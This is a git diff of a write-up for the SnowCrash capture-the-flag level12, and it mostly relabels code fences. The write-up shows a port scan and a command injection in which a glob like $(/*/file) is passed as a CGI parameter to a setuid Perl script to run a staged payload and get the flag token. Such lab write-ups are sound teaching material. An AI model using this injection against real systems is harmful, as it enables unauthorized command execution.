@@ -1,6 +1,6 @@
 # Abstract
 
-```shell
+```console
 level12@SnowCrash:~$ echo "getflag > /tmp/flag" > /tmp/FILE
 level12@SnowCrash:~$ chmod 777 /tmp/FILE
 level12@SnowCrash:~$ curl 'http://localhost:4646/level12.pl?x=$(/*/file)'
@@ -13,13 +13,13 @@ Check flag.Here is your token : g1qKMiRpXf53AWhDaU7FEkczr
 # Steps
 ## Initital indications
 
-```shell
+```console
 level12@SnowCrash:~$ ls -l
 total 4
 -rwsr-sr-x+ 1 flag12 level12 464 Mar  5  2016 level12.pl
 ```
 
-```shell
+```console
 level12@SnowCrash:~$ find / -user flag12 -print 2>/dev/null
 /var/www/level12
 /var/www/level12/level12.pl
@@ -61,7 +61,7 @@ n(t(param("x"), param("y")));
 ```
 
 When executing it with `./level12.pl`, we can see the following in the terminal:
-```shell
+```console
 Content-type: text/html
 
 ..level12@SnowCrash:~$
@@ -75,7 +75,8 @@ If we summarize the information gained so far (Perl script, flag12 ownership of 
 
 Port scanning with [netcat](https://github.com/hennneh/snow-crash/wiki/Commands-and-Tools#netcat) leads to following information:
 
-```level12@SnowCrash:~$ nc -z -v 192.168.178.45 1-10000 2>&1 | grep "succeeded"
+```console
+level12@SnowCrash:~$ nc -z -v 192.168.178.45 1-10000 2>&1 | grep "succeeded"
 Connection to 192.168.178.45 80 port [tcp/http] succeeded!
 Connection to 192.168.178.45 4242 port [tcp/*] succeeded!
 Connection to 192.168.178.45 4646 port [tcp/*] succeeded!
@@ -125,19 +126,19 @@ So whatever `x` we enter, it will be transformed to upper case. Our filename the
 
 Putting it all together, we need a file for the command injection that doesn't contain lower case characters in its name (`FILE`). The output of the command injection should be stored in a dedicated file (`flag`).
 
-```shell
+```console
 level12@SnowCrash:~$ echo "getflag > /tmp/flag" > /tmp/FILE
 level12@SnowCrash:~$ chmod 777 /tmp/FILE
 ```
 
 Then we just pass the file name as argument in a `curl` command call or a browser call and the injected command `getflag` should be executed.
 
-```shell
+```console
 level12@SnowCrash:~$ curl 'http://localhost:4646/level12.pl?x=$(/*/file)'
 ```
 
 Now we just need to print the content:
-```shell
+```console
 level12@SnowCrash:~$ cat /tmp/flag
 Check flag.Here is your token : g1qKMiRpXf53AWhDaU7FEkczr
 ```
